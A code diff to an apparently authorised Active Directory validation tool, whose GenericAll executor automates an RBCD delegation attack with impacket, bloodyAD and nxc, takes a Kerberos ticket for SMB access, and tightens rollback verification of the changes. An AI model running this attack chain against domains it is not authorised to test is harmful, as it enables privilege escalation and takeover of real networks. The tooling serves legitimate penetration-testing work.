@@ -50,6 +50,8 @@ from .base import (SecretReveal, ValidationExecutor, ExecutorContext, Validation
                    RunResult, redact_argv, ToolAttempt, first_successful,
                    Capability, CAP_NONE, CAP_NT_HASH, CAP_CONTROL, ControlGrant)
 from .acl_common import dacledit_read_argv, confirm_ace, _RE_ACE_GENERIC_ALL, _RE_ACE_GENERIC_WRITE
+from ._cleanup_auth import impacket_cleanup_auth
+from ._ticket_smb import ticket_smb_access
 from .shadow_creds import _RE_SHADOW_HASH, _RE_SHADOW_RESTORE
 from .roast import DEFAULT_WORDLIST
 
@@ -73,7 +75,8 @@ _RE_GA_BLOODYAD_RBCD_OK = re.compile(
     r"can (now )?act on behalf|rbcd.*(written|added)|Successfully", re.I)
 _RE_GA_RBCD_FLUSH_OK = re.compile(r"(Delegation rights flushed|rights (modified|updated) successfully)", re.I)
 _RE_GA_RBCD_READ_OK = re.compile(r"allowed to act on behalf|Accounts allowed to act", re.I)
-_RE_GA_ADDCOMPUTER_DEL_OK = re.compile(r"Successfully deleted (machine|computer) account", re.I)
+_RE_GA_RBCD_EMPTY = re.compile(r"Attribute msDS-AllowedToActOnBehalfOfOtherIdentity is empty", re.I)
+_RE_GA_ADDCOMPUTER_DEL_OK = re.compile(r"Successfully deleted(?: (?:machine|computer) account)?\s+", re.I)
 _RE_GA_GETST_TICKET = re.compile(r"(Saving|Updating) ticket in\s+(\S+)", re.I)
 
 
@@ -353,7 +356,10 @@ class GenericAllExecutor(ValidationExecutor):
             return self._artifact(steps, gate, mutation, None, False, ["control_not_established"])
 
         # 0) confirm the PRECONDITION ACE over the target -- shared by all pivots
-        read_argv = dacledit_read_argv(cfg, target, dc)
+        # Impacket's -target accepts the computer sAMAccountName, not its DNS
+        # host name. The RBCD write below addresses that same computer account.
+        acl_target = f"{_short_name(target).rstrip('$')}$" if pivot == "rbcd" else target
+        read_argv = dacledit_read_argv(cfg, acl_target, dc)
         res = ctx.runner.run(read_argv, timeout=cfg.tool_timeout_s, cwd=str(out_dir))
         read_text = (res.stdout or "") + (res.stderr or "")
         confirmed = confirm_ace(res, read_text, trustee=cfg.username or "",
@@ -454,7 +460,7 @@ class GenericAllExecutor(ValidationExecutor):
             complete = bool(ok)
             if mutation["applied"]:
                 self._rollback_spn(ctx, cfg, target, spn, mutation, steps, errors, record)
-                complete = bool(ok and mutation["rollback"]["performed"])
+                complete = bool(ok and mutation["rollback"]["verified"])
             return self._artifact(steps, gate, mutation, terminal_fact, complete, errors)
 
         set_argv = _bloodyad_auth_argv(cfg, dc) + ["set", "object", target,
@@ -698,17 +704,10 @@ class GenericAllExecutor(ValidationExecutor):
         # 4) ticket-backed access = the terminal proof ----------------------
         terminal_fact: Optional[dict] = None
         if getst_ok:
-            nxc_argv = ["nxc", "smb", target, "-k", "--use-kcache",
-                        *netresolve.nxc_kerberos_flags(cfg)]
-            res = ctx.runner.run(nxc_argv, timeout=cfg.tool_timeout_s,
-                                 env={"KRB5CCNAME": ticket}, cwd=str(out_dir))
-            out = res.stdout or ""
-            nxc_ok = bool(_RE_NXC_PWNED.search(out) or _RE_NXC_AUTH_OK.search(out))
-            record("nxc_access", nxc_argv, res, nxc_ok,
-                   note="pwn3d" if _RE_NXC_PWNED.search(out) else "auth" if nxc_ok else "")
+            nxc_ok, access_method, out = ticket_smb_access(
+                ctx, target, impersonate, ticket, out_dir, record)
             if not nxc_ok:
-                diag = netresolve.classify_resolution_failure(
-                    cfg, target, out + "\n" + (res.stderr or ""))
+                diag = netresolve.classify_resolution_failure(cfg, target, out)
                 if diag:
                     errors.append(diag)
             terminal_fact = proof.build_terminal_fact(
@@ -717,8 +716,7 @@ class GenericAllExecutor(ValidationExecutor):
                            f"{new}$ -> {vsam}$ (reached through a confirmed "
                            "GenericAll/GenericWrite ACE); ticket-backed SMB access"),
                 proof_token=proof.proof_token("GENERIC-ALL", "rbcd", target, impersonate,
-                                              new, "pwn3d" if _RE_NXC_PWNED.search(out)
-                                              else "auth"),
+                                              new, access_method),
                 extra={"target": vsam, "delegate_from": f"{new}$"},
             )
         else:
@@ -728,7 +726,8 @@ class GenericAllExecutor(ValidationExecutor):
         self._rollback_rbcd(ctx, cfg, vsam, new, op_target, op_extra, mutation,
                            steps, errors, record)
 
-        complete = getst_ok and mutation["rollback"]["performed"]
+        complete = bool(terminal_fact and terminal_fact["ok"]
+                        and mutation["rollback"]["verified"])
         return self._artifact(steps, gate, mutation, terminal_fact, complete, errors)
 
     def _rollback_rbcd(self, ctx, cfg, vsam, new, op_target, op_extra, mutation,
@@ -743,26 +742,32 @@ class GenericAllExecutor(ValidationExecutor):
             return
         mutation["rollback"]["performed"] = True
         mutation["rollback"]["method"] = "rbcd -action flush ; addcomputer -delete"
+        rollback_target, rollback_extra = impacket_cleanup_auth(
+            cfg, op_target, op_extra, errors)
 
         flush_argv = ["impacket-rbcd", "-delegate-to", f"{vsam}$", "-action", "flush",
-                      "-dc-ip", dc, *op_extra, op_target]
+                      "-dc-ip", dc, *rollback_extra, rollback_target]
         res = ctx.runner.run(flush_argv, timeout=cfg.tool_timeout_s)
-        flush_ok = bool(_RE_GA_RBCD_FLUSH_OK.search(res.stdout or ""))
+        flush_ok = (res.returncode == 0 and not res.error and not res.timed_out
+                    and bool(_RE_GA_RBCD_FLUSH_OK.search(res.stdout or "")))
         record("rollback_rbcd_flush", flush_argv, res, flush_ok)
 
         read_argv = ["impacket-rbcd", "-delegate-to", f"{vsam}$", "-action", "read",
-                     "-dc-ip", dc, *op_extra, op_target]
+                     "-dc-ip", dc, *rollback_extra, rollback_target]
         res = ctx.runner.run(read_argv, timeout=cfg.tool_timeout_s)
         read_out = res.stdout or ""
-        cleared = (bool(_RE_GA_RBCD_READ_OK.search(read_out))
+        cleared = (res.returncode == 0 and not res.error and not res.timed_out
+                   and bool(_RE_GA_RBCD_READ_OK.search(read_out)
+                            or _RE_GA_RBCD_EMPTY.search(read_out))
                    and f"{new}$".lower() not in read_out.lower())
         record("rollback_verify_read", read_argv, res, cleared,
                note="SD cleared" if cleared else "principal still present")
 
         del_argv = ["impacket-addcomputer", "-computer-name", f"{new}$", "-delete",
-                    "-dc-ip", dc, *op_extra, op_target]
+                    "-dc-ip", dc, *rollback_extra, rollback_target]
         res = ctx.runner.run(del_argv, timeout=cfg.tool_timeout_s)
-        del_ok = bool(_RE_GA_ADDCOMPUTER_DEL_OK.search(res.stdout or ""))
+        del_ok = (res.returncode == 0 and not res.error and not res.timed_out
+                  and bool(_RE_GA_ADDCOMPUTER_DEL_OK.search(res.stdout or "")))
         record("rollback_delete_computer", del_argv, res, del_ok)
 
         mutation["rollback"]["verified"] = bool(flush_ok and cleared and del_ok)
